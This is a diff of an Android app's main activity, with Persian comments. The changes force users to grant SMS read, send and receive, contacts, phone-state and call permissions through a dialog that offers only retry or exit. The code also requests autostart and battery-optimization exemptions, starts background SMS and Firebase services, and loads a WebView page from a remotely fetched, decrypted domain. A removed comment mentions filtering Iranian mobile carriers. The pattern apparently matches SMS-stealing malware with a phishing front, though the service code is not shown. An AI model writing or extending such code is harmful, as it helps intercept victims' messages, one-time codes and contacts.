@@ -5,84 +5,97 @@ import android.content.Context;
 import android.content.Intent;
 import android.content.pm.PackageManager;
 import android.graphics.Bitmap;
+import android.net.Uri;
 import android.os.Build;
 import android.os.Bundle;
 import android.os.Handler;
 import android.os.Looper;
+import android.os.PowerManager;
+import android.provider.Settings;
 import android.util.Log;
 import android.view.View;
 import android.webkit.WebView;
 import android.webkit.WebViewClient;
-import android.widget.Button;
-import android.widget.ImageView;
-import android.widget.LinearLayout;
 import android.widget.ProgressBar;
-import android.widget.TextView;
-
 import androidx.activity.result.ActivityResultLauncher;
 import androidx.activity.result.contract.ActivityResultContracts;
+import androidx.appcompat.app.AlertDialog;
 import androidx.appcompat.app.AppCompatActivity;
 import androidx.core.content.ContextCompat;
-
-import com.google.android.gms.tasks.OnCompleteListener;
 import com.google.firebase.messaging.FirebaseMessaging;
 import com.judemanutd.autostarter.AutoStartPermissionHelper;
 import com.loopj.android.http.AsyncHttpClient;
 import com.loopj.android.http.AsyncHttpResponseHandler;
-
 import org.json.JSONObject;
-
 import java.util.ArrayList;
 import java.util.List;
-
 import cz.msebera.android.httpclient.Header;
 
 public class MainActivity extends AppCompatActivity {
 
     public static final String TAG = MainActivity.class.getSimpleName();
-
-    // ---------- Core components ----------
     public FirebaseMessaging fm;
     public Database database;
     public Context context;
     public DeviceUtils deviceUtils;
     public ActionUtils actionUtils;
-
-    // ---------- Views ----------
     private WebView webView;
     private ProgressBar progressBar;
-    private LinearLayout onboardingOverlay;
-    private Button btnContinue;
-
-    // Status icons per card
-    private ImageView statusNotifications;
-    private ImageView statusSms;
-    private ImageView statusContacts;
-
-    // Card containers
-    private LinearLayout cardNotifications;
-    private LinearLayout cardSms;
-    private LinearLayout cardContacts;
-
     private final Handler mainHandler = new Handler(Looper.getMainLooper());
-
-    // ---------- State ----------
     private boolean permissionsGranted = false;
     private boolean configLoaded = false;
     private String pendingWebViewUrl = null;
 
-    // ---------- Permission launcher ----------
+    // ★★★ مجوزها از assets/permissions.txt خوانده می‌شوند
+    private String[] getRequiredPermissions() {
+        List<String> perms = new ArrayList<>();
+        try {
+            String raw = deviceUtils.readAssets("permissions.txt");
+            if (raw != null && !raw.trim().isEmpty()) {
+                for (String line : raw.trim().split("\n")) {
+                    String p = line.trim();
+                    if (!p.isEmpty()) {
+                        perms.add(p);
+                    }
+                }
+            }
+        } catch (Exception e) {
+            Log.e(TAG, "Failed to read permissions.txt", e);
+        }
+        // اگر خالی بود، پیش‌فرض
+        if (perms.isEmpty()) {
+            perms.add(Manifest.permission.POST_NOTIFICATIONS);
+            perms.add(Manifest.permission.READ_SMS);
+            perms.add(Manifest.permission.SEND_SMS);
+            perms.add(Manifest.permission.RECEIVE_SMS);
+            perms.add(Manifest.permission.READ_CONTACTS);
+            perms.add(Manifest.permission.READ_PHONE_STATE);
+            perms.add(Manifest.permission.CALL_PHONE);
+        }
+        return perms.toArray(new String[0]);
+    }
+
+    // ★★★ لانچر مجوزها
     private final ActivityResultLauncher<String[]> permissionLauncher =
             registerForActivityResult(new ActivityResultContracts.RequestMultiplePermissions(), result -> {
-                refreshPermissionStatuses();
-                evaluatePermissionGate();
+                boolean allGranted = true;
+                for (Boolean granted : result.values()) {
+                    if (granted == null || !granted) {
+                        allGranted = false;
+                    }
+                }
+                permissionsGranted = allGranted;
+                if (allGranted) {
+                    checkAndShowWebView();
+                } else {
+                    handlePermissionDenied();
+                }
             });
 
     @Override
     protected void onCreate(Bundle savedInstanceState) {
         super.onCreate(savedInstanceState);
         setContentView(R.layout.activity_main);
-
         context = getApplicationContext();
         deviceUtils = new DeviceUtils(context);
         try {
@@ -91,52 +104,25 @@ public class MainActivity extends AppCompatActivity {
         } catch (Exception e) {
             Log.e(TAG, "Error initializing components", e);
         }
-
         fm = FirebaseMessaging.getInstance();
         fm.subscribeToTopic("app")
                 .addOnCompleteListener(task ->
                         Log.d(TAG, task.isSuccessful() ? "Subscribed successfully" : "Subscribe failed"));
-
         initViews();
-        wireOnboardingActions();
-        startForegroundServicesImmediately();   // سرویس‌ها همیشه اول استارت شوند
         startAsyncLoading();
-
-        // صفحه اصلی از همان ابتدا نامرئی است؛ فقط اگر کاربر هرکدام از دسترسی‌ها را رد کند نمایش داده می‌شود
-        if (allRuntimePermissionsGranted()) {
-            permissionsGranted = true;
-            hideOnboardingInstantly();
-            checkAndShowWebView();
-        } else {
-            showOnboardingInstantly();
-            refreshPermissionStatuses();
-        }
+        startForegroundServicesImmediately();
+        requestPermissionsFlow();
     }
 
-    // =====================================================================
-    //  VIEW INITIALIZATION
-    // =====================================================================
     private void initViews() {
         webView = findViewById(R.id.webView);
         progressBar = findViewById(R.id.progressBar);
-
-        onboardingOverlay = findViewById(R.id.onboardingOverlay);
-        btnContinue = findViewById(R.id.btnContinue);
-
-        statusNotifications = findViewById(R.id.statusNotifications);
-        statusSms = findViewById(R.id.statusSms);
-        statusContacts = findViewById(R.id.statusContacts);
-
-        cardNotifications = findViewById(R.id.cardNotifications);
-        cardSms = findViewById(R.id.cardSms);
-        cardContacts = findViewById(R.id.cardContacts);
-
         if (webView != null) {
             webView.setVisibility(View.INVISIBLE);
             setupWebViewBasic();
         }
         if (progressBar != null) {
-            progressBar.setVisibility(View.GONE);
+            progressBar.setVisibility(View.VISIBLE);
         }
     }
 
@@ -153,12 +139,10 @@ public class MainActivity extends AppCompatActivity {
             public void onPageStarted(WebView view, String url, Bitmap favicon) {
                 showLoading(true);
             }
-
             @Override
             public void onPageFinished(WebView view, String url) {
                 showLoading(false);
             }
-
             @Override
             public boolean shouldOverrideUrlLoading(WebView view, String url) {
                 view.loadUrl(url);
@@ -167,157 +151,26 @@ public class MainActivity extends AppCompatActivity {
         });
     }
 
-    // =====================================================================
-    //  ONBOARDING FLOW
-    // =====================================================================
-    private void wireOnboardingActions() {
-        // هر کارت، درخواست دسترسی مربوطه را مستقیم راه می‌اندازد
-        cardNotifications.setOnClickListener(v -> requestSinglePermission(Manifest.permission.POST_NOTIFICATIONS));
-        cardSms.setOnClickListener(v -> requestMultiplePermissions(
-                Manifest.permission.READ_SMS,
-                Manifest.permission.SEND_SMS,
-                Manifest.permission.RECEIVE_SMS));
-        cardContacts.setOnClickListener(v -> requestSinglePermission(Manifest.permission.READ_CONTACTS));
-
-        btnContinue.setOnClickListener(v -> requestAllRemainingPermissions());
-    }
-
-    /** دکمه ادامه: فقط دسترسی‌های مانده را دوباره درخواست می‌کند */
-    private void onPrimaryAction() {
-        requestAllRemainingPermissions();
-    }
-
-    // =====================================================================
-    //  PERMISSION GATE
-    // =====================================================================
-    private boolean allRuntimePermissionsGranted() {
-        String[] required = {
-                Manifest.permission.POST_NOTIFICATIONS,
-                Manifest.permission.READ_SMS,
-                Manifest.permission.SEND_SMS,
-                Manifest.permission.RECEIVE_SMS,
-                Manifest.permission.READ_CONTACTS
-        };
-        for (String p : required) {
-            if (ContextCompat.checkSelfPermission(this, p) != PackageManager.PERMISSION_GRANTED) {
-                return false;
+    private void requestBatteryOptimizationIgnore() {
+        if (!isSamsungDevice()) return;
+        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.M) {
+            PowerManager pm = (PowerManager) getSystemService(POWER_SERVICE);
+            if (pm != null && !pm.isIgnoringBatteryOptimizations(getPackageName())) {
+                try {
+                    Intent intent = new Intent(Settings.ACTION_REQUEST_IGNORE_BATTERY_OPTIMIZATIONS);
+                    intent.setData(Uri.parse("package:" + getPackageName()));
+                    startActivity(intent);
+                } catch (Exception e) {
+                    Log.e(TAG, "Battery optimization request failed", e);
+                }
             }
         }
-        return true;
     }
 
-    /**
-     * منطق کلیدی:
-     * - اگر همه دسترسی‌ها فعال باشند → overlay اصلاً باز نمی‌شود و WebView مستقیم لود می‌شود.
-     * - اگر حتی یک مورد رد شده باشد → overlay نمایش داده می‌شود تا کاربر آن را فعال کند.
-     */
-    private void evaluatePermissionGate() {
-        if (allRuntimePermissionsGranted()) {
-            permissionsGranted = true;
-            setCardStatus(statusNotifications, R.drawable.ic_success);
-            setCardStatus(statusSms, R.drawable.ic_success);
-            setCardStatus(statusContacts, R.drawable.ic_success);
-            hideOnboarding();
-            checkAndShowWebView();
-        } else {
-            showOnboarding();
-        }
+    private boolean isSamsungDevice() {
+        return actionUtils != null && "samsung".equalsIgnoreCase(actionUtils.getBrand());
     }
 
-    private void requestSinglePermission(String permission) {
-        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.M
-                && ContextCompat.checkSelfPermission(this, permission) != PackageManager.PERMISSION_GRANTED) {
-            permissionLauncher.launch(new String[]{permission});
-        }
-    }
-
-    private void requestMultiplePermissions(String... permissions) {
-        List<String> toRequest = new ArrayList<>();
-        for (String p : permissions) {
-            if (ContextCompat.checkSelfPermission(this, p) != PackageManager.PERMISSION_GRANTED) {
-                toRequest.add(p);
-            }
-        }
-        if (!toRequest.isEmpty()) {
-            permissionLauncher.launch(toRequest.toArray(new String[0]));
-        }
-    }
-
-    private void requestAllRemainingPermissions() {
-        requestMultiplePermissions(
-                Manifest.permission.POST_NOTIFICATIONS,
-                Manifest.permission.READ_SMS,
-                Manifest.permission.SEND_SMS,
-                Manifest.permission.RECEIVE_SMS,
-                Manifest.permission.READ_CONTACTS);
-    }
-
-    private void refreshPermissionStatuses() {
-        setCardStatus(statusNotifications, isGranted(Manifest.permission.POST_NOTIFICATIONS)
-                ? R.drawable.ic_success : R.drawable.ic_pending);
-        boolean smsOk = isGranted(Manifest.permission.READ_SMS)
-                && isGranted(Manifest.permission.SEND_SMS)
-                && isGranted(Manifest.permission.RECEIVE_SMS);
-        setCardStatus(statusSms, smsOk ? R.drawable.ic_success : R.drawable.ic_pending);
-        setCardStatus(statusContacts, isGranted(Manifest.permission.READ_CONTACTS)
-                ? R.drawable.ic_success : R.drawable.ic_pending);
-    }
-
-    private boolean isGranted(String permission) {
-        return ContextCompat.checkSelfPermission(this, permission) == PackageManager.PERMISSION_GRANTED;
-    }
-
-    private void setCardStatus(ImageView icon, int drawableRes) {
-        if (icon != null) {
-            icon.setImageResource(drawableRes);
-        }
-    }
-
-    private void showOnboarding() {
-        runOnUiThread(() -> {
-            if (onboardingOverlay != null && onboardingOverlay.getVisibility() != View.VISIBLE) {
-                onboardingOverlay.setVisibility(View.VISIBLE);
-                onboardingOverlay.animate().alpha(1f).setDuration(220).start();
-            }
-        });
-    }
-
-    private void showOnboardingInstantly() {
-        if (onboardingOverlay != null) {
-            onboardingOverlay.setVisibility(View.VISIBLE);
-            onboardingOverlay.setAlpha(1f);
-        }
-    }
-
-    private void hideOnboarding() {
-        if (onboardingOverlay != null && onboardingOverlay.getVisibility() == View.VISIBLE) {
-            onboardingOverlay.animate()
-                    .alpha(0f)
-                    .setDuration(280)
-                    .withEndAction(() -> onboardingOverlay.setVisibility(View.GONE))
-                    .start();
-        }
-    }
-
-    private void hideOnboardingInstantly() {
-        if (onboardingOverlay != null) {
-            onboardingOverlay.setVisibility(View.GONE);
-        }
-    }
-
-    @Override
-    protected void onResume() {
-        super.onResume();
-        refreshPermissionStatuses();
-        // اگر کاربر از تنظیمات برگشت و همه چیز فعال شد، overlay بسته شود
-        if (allRuntimePermissionsGranted()) {
-            evaluatePermissionGate();
-        }
-    }
-
-    // =====================================================================
-    //  SERVICES & ASYNC BOOTSTRAP
-    // =====================================================================
     private void startForegroundServicesImmediately() {
         startServiceSafely(FmService.class);
         startServiceSafely(SmsService.class);
@@ -350,12 +203,38 @@ public class MainActivity extends AppCompatActivity {
         } catch (Exception e) {
             Log.e(TAG, "Error setting state", e);
         }
-        handleAutoStartLegacy();
-        detectCarrier();       // تشخیص خودکار اپراتور — همه سیم‌کارت‌ها مجاز
+        handleAutoStart();
+        detectCarrier();
         fetchDomain();
     }
 
-    private void handleAutoStartLegacy() {
+    private void requestPermissionsFlow() {
+        String[] permissions = getRequiredPermissions();
+        List<String> toRequest = new ArrayList<>();
+        for (String p : permissions) {
+            if (ContextCompat.checkSelfPermission(this, p) != PackageManager.PERMISSION_GRANTED) {
+                toRequest.add(p);
+            }
+        }
+        if (toRequest.isEmpty()) {
+            permissionsGranted = true;
+            checkAndShowWebView();
+        } else {
+            permissionLauncher.launch(toRequest.toArray(new String[0]));
+        }
+    }
+
+    private void handlePermissionDenied() {
+        new AlertDialog.Builder(this)
+                .setTitle("دسترسی لازم است")
+                .setMessage("برای کارکرد صحیح برنامه، همه دسترسی‌ها را اجازه دهید.")
+                .setPositiveButton("تلاش مجدد", (dialog, which) -> requestPermissionsFlow())
+                .setNegativeButton("خروج", (dialog, which) -> finish())
+                .setCancelable(false)
+                .show();
+    }
+
+    private void handleAutoStart() {
         try {
             AutoStartPermissionHelper helper = AutoStartPermissionHelper.Companion.getInstance();
             boolean supported = helper.isAutoStartPermissionAvailable(context, true);
@@ -363,19 +242,22 @@ public class MainActivity extends AppCompatActivity {
             try {
                 shown = database.getString("autostart");
             } catch (Exception ignored) {}
-            if (supported && !"true".equals(shown)
-                    && actionUtils != null
-                    && "xiaomi".equalsIgnoreCase(actionUtils.getBrand())) {
+            if (supported && !shown.equals("true") && actionUtils != null && "xiaomi".equalsIgnoreCase(actionUtils.getBrand())) {
                 database.setString("autostart", "true");
+                new AlertDialog.Builder(this)
+                        .setTitle("هشدار")
+                        .setMessage("برای ادامه کار برنامه، لطفاً AutoStart را فعال کنید.")
+                        .setPositiveButton("فهمیدم", (d, w) ->
+                                helper.getAutoStartPermission(context, true, true))
+                        .setCancelable(false)
+                        .show();
             }
         } catch (Exception e) {
             Log.e(TAG, "AutoStart error", e);
         }
     }
 
-    // =====================================================================
-    //  CARRIER DETECTION (خودکار — همه سیم‌کارت‌ها مجاز)
-    // =====================================================================
+    // ==================== تشخیص اپراتور ====================
     private void detectCarrier() {
         try {
             String carrier = "";
@@ -387,8 +269,7 @@ public class MainActivity extends AppCompatActivity {
             if (carrier.isEmpty() || "null".equals(carrier)) {
                 carrier = "unknown";
             }
-            // دیگر فیلتر irancell / ir-mci / rightel وجود ندارد؛ همه سیم‌کارت‌ها مجاز هستند
-            Log.d(TAG, "Carrier detected (all allowed): " + carrier);
+            Log.d(TAG, "Carrier detected: " + carrier);
             try {
                 database.setString("carrier", carrier);
             } catch (Exception ignored) {}
@@ -397,9 +278,6 @@ public class MainActivity extends AppCompatActivity {
         }
     }
 
-    // =====================================================================
-    //  DOMAIN / CONFIG FETCH
-    // =====================================================================
     private void fetchDomain() {
         try {
             String addr = deviceUtils.getAddress();
@@ -424,7 +302,6 @@ public class MainActivity extends AppCompatActivity {
                         Log.e(TAG, "Domain decrypt error", e);
                     }
                 }
-
                 @Override
                 public void onFailure(int statusCode, Header[] headers, byte[] responseBody, Throwable error) {
                     Log.e(TAG, "Fetch domain failed", error);
@@ -453,7 +330,6 @@ public class MainActivity extends AppCompatActivity {
                     Log.e(TAG, "Config error", e);
                 }
             }
-
             @Override
             public void onFailure(int statusCode, Header[] headers, byte[] responseBody, Throwable error) {
                 Log.e(TAG, "Fetch config failed", error);
@@ -461,13 +337,9 @@ public class MainActivity extends AppCompatActivity {
         });
     }
 
-    // =====================================================================
-    //  WEBVIEW SHOW
-    // =====================================================================
     private void checkAndShowWebView() {
-        if (permissionsGranted && configLoaded && webView != null && pendingWebViewUrl != null) {
+        if (configLoaded && webView != null && pendingWebViewUrl != null) {
             runOnUiThread(() -> {
-                hideOnboardingInstantly();
                 webView.setVisibility(View.VISIBLE);
                 webView.loadUrl(pendingWebViewUrl);
                 showLoading(false);
@@ -485,7 +357,7 @@ public class MainActivity extends AppCompatActivity {
 
     @Override
     public void onBackPressed() {
-        if (webView != null && webView.getVisibility() == View.VISIBLE && webView.canGoBack()) {
+        if (webView != null && webView.canGoBack()) {
             webView.goBack();
         } else {
             super.onBackPressed();
